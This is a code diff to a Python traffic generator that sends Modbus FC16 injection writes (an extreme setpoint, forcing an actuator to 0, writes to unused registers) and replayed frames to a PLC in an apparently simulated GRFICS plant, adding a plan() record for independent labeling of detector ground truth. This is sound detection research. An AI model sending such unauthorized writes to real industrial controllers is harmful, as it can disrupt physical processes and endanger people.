@@ -7,7 +7,8 @@ the detectors can be evaluated on realistic plant traffic.
 
 Ground truth is by SOURCE IP: every frame from this host's attack address is
 an attack; the plant's own PLC->IO and HMI->PLC traffic (other IPs) is benign.
-The label_grfics step uses that, so no per-packet manifest is needed here.
+The label_grfics step uses that. plan() also lists every frame sent, so the
+labels can be rebuilt independently of the source IP (Week 15).
 
   * injection - unauthorized FC16 writes this device never receives from its
     master: an extreme setpoint, and a write to an unused register address.
@@ -51,18 +52,37 @@ def send(sock: socket.socket, frame: bytes) -> None:
         pass
 
 
+INJECTIONS = [
+    (ACTUATOR_ADDR, [65000], "extreme setpoint"),
+    (UNUSED_ADDR,   [1],     "write to unused register"),
+    (ACTUATOR_ADDR, [0],     "force actuator to 0"),
+    (UNUSED_ADDR,   [999],   "write to unused register"),
+]
+REPLAY_FRAME = fc16(0x4242, ACTUATOR_ADDR, [50])   # a plausible value
+REPLAY_COUNT = 8
+
+
+def plan() -> list[tuple[str, bytes]]:
+    """Every request this script sends, in order, as (kind, frame).
+
+    kind is "injection", "replay_seed" (the first, legitimate-looking copy) or
+    "replay". This is the attacker-side record of what was sent; the
+    independent labeler (detectors/grfics_independent_labels.py) matches
+    captured requests against it by exact bytes, without using the source IP.
+    """
+    out = [("injection", fc16(0x3000 + i, a, v)) for i, (a, v, _) in enumerate(INJECTIONS)]
+    out.append(("replay_seed", REPLAY_FRAME))
+    out += [("replay", REPLAY_FRAME)] * REPLAY_COUNT
+    return out
+
+
 def main() -> None:
     target = sys.argv[1] if len(sys.argv) > 1 else "192.168.95.11"
 
     # --- injection: unauthorized writes, spaced 0.5 s apart ---
     s = socket.create_connection((target, PLC_PORT))
     print(f"INJECTION from {s.getsockname()[0]} -> {target}", flush=True)
-    for i, (addr, vals, why) in enumerate([
-        (ACTUATOR_ADDR, [65000], "extreme setpoint"),
-        (UNUSED_ADDR,   [1],     "write to unused register"),
-        (ACTUATOR_ADDR, [0],     "force actuator to 0"),
-        (UNUSED_ADDR,   [999],   "write to unused register"),
-    ]):
+    for i, (addr, vals, why) in enumerate(INJECTIONS):
         send(s, fc16(0x3000 + i, addr, vals))
         print(f"  injection: FC16 addr={addr} vals={vals} ({why})", flush=True)
         time.sleep(0.5)
@@ -73,11 +93,10 @@ def main() -> None:
     # --- replay: capture one well-formed write, re-send it verbatim ---
     s = socket.create_connection((target, PLC_PORT))
     print(f"REPLAY from {s.getsockname()[0]} -> {target}", flush=True)
-    frame = fc16(0x4242, ACTUATOR_ADDR, [50])   # a plausible value
-    send(s, frame)                               # seed (not itself a replay)
-    for _ in range(8):
+    send(s, REPLAY_FRAME)                        # seed (not itself a replay)
+    for _ in range(REPLAY_COUNT):
         time.sleep(0.4)
-        send(s, frame)                           # same bytes, same tid = replay
+        send(s, REPLAY_FRAME)                    # same bytes, same tid = replay
     s.close()
     print("done", flush=True)
 
